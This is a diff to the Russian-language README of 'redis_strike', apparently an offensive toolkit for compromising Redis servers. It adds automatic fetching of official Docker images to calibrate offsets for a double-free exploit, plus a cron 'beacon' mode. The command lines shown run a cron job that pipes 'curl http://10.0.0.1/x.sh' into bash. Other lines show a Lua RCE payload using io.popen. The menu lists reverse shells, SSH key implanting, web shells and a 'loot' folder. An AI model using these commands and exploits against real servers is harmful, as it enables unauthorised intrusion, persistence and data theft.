@@ -22,7 +22,7 @@ python3 redis_strike.py
 ```
 0) подключиться / сменить цель     # IP, порт, ACL-логин, пароль
 1) информация и проверка векторов
-2) cron -> reverse shell
+2) cron -> reverse shell / beacon
 3) SSH authorized_keys
 4) веб-шелл
 5) CVE-2022-0543 (Lua RCE)
@@ -71,6 +71,9 @@ python3 redis_strike.py --host 10.0.0.5 --password secret --stream "id"
 # снять offsets с копии бинаря и libc целевой сборки
 python3 redis_strike.py --host 10.0.0.5 --password secret \
   --stream-calibrate ./redis-server ./libc.so.6
+
+# скачать официальный образ и снять профиль автоматически
+python3 redis_strike.py --host 10.0.0.5 --stream-fetch 6.0.20
 
 # cron с произвольной командой
 python3 redis_strike.py --host 10.0.0.5 --cron "curl http://10.0.0.1/x.sh | bash"
@@ -158,21 +161,27 @@ build `96755008bc30dc8c`, glibc 2.31) и `redis:6.0.20` (build
 `exploits/cve_2026_66373/profiles/` и подхватываются по `redis_build_id`
 из `INFO`.
 
-Для другой сборки профиль снимается автоматически:
+Если цель крутится в официальном образе, бинарь качается сам:
+
+```bash
+python3 redis_strike.py --host 127.0.0.1 --port 6379 --stream-fetch 6.0.20
+```
+
+`fetch_build.py` тянет `library/redis:<tag>` из Docker Hub через registry
+API (docker не нужен), вытаскивает `redis-server` и `libc`, сверяет
+`build id` с целью. Совпал — профиль сохраняется; не совпал — скажет, что
+сборка другая, и не станет гадать. Внутри пункта 13 тег спрашивается, если
+профиля нет: `Enter` — перейти к локальному бинарю.
+
+Для цели, собранной не из официального образа, нужен её `redis-server` и
+`libc.so.6`:
 
 ```bash
 python3 redis_strike.py --host 127.0.0.1 --port 6379 --password exploitme \
   --stream-calibrate /path/to/redis-server /path/to/libc.so.6
 ```
 
-Отсюда же внутри пункта 13: если профиля нет, инструмент предлагает
-откалибровать локальную копию бинаря и сохраняет результат под build id
-цели. Вручную:
-
-```bash
-cd exploits/cve_2026_66373
-./calibrate.sh /path/to/redis-server /path/to/libc.so.6
-```
+Вручную: `cd exploits/cve_2026_66373 && ./calibrate.sh <redis-server> <libc.so.6>`.
 
 Скрипт не запускает бинарь — только `nm`, `objdump`, `readelf`, поэтому
 библиотеки цели должны лежать рядом файлами. Первый прогон на новой
@@ -198,6 +207,27 @@ local io=l(); local f=io.popen("id","r"); return f:read("*a")' 0
 ```
 
 Набор перебирает типовые пути для x86_64, aarch64, armhf, i386.
+Если в сборке включён strict lua, `package` недоступен — пункт «информация»
+покажет `package/loadlib (0543)   нет (strict lua)`, и в матрице
+CVE-2022-0543 будет `нет (strict lua)` вместо `проверить`.
+
+### cron и beacon
+
+Пункт 2 умеет два режима:
+
+1. **reverse shell** — нужен `LHOST`, доступный с цели.
+2. **beacon в Redis** — cron пишет ключ обратно в Redis самой цели
+   (`redis-cli` или `/dev/tcp`), инструмент ждёт его до 75 секунд.
+   Работает без слушателя, NAT и проброса портов.
+
+Beacon отвечает на главный вопрос честно: файл записан — но жив ли cron.
+В контейнерах официального образа `/etc/cron.d` и `/var/spool/cron`
+обычно отсутствуют, и тогда инструмент прямо говорит, что вектор мёртв,
+вместо ложного «готово».
+
+Если `LHOST` попадает в fake-IP диапазон VPN (`198.18.0.0/15`), CGNAT
+(`100.64.0.0/10`) или link-local, набор предупредит и попросит внешний
+адрес: по такому адресу цель до нас не дозвонится.
 
 ### Replication RCE
 
@@ -240,8 +270,9 @@ redis-strike/
 │   └── exp.so             # собирается автоматически
 ├── exploits/
 │   ├── cve_2025_49844/    # RediShell PoC (saneki), MIT
-│   ├── cve_2026_66373/    # stream NACK double free PoC + calibrate.sh
-│   │   └── profiles/      # offsets по build id (6.2.11, 6.0.20)
+│   ├── cve_2026_66373/    # stream NACK double free PoC
+│   │   ├── profiles/      # offsets по build id (6.2.11, 6.0.20)
+│   │   └── fetch_build.py # вытянуть redis-server из Docker Hub
 │   ├── wheels/            # redis + iced-x86 для офлайн-установки
 │   └── .venv/             # создаётся при первом запуске RediShell
 ├── loot/                  # выгрузка (info, сгенерированные ключи)
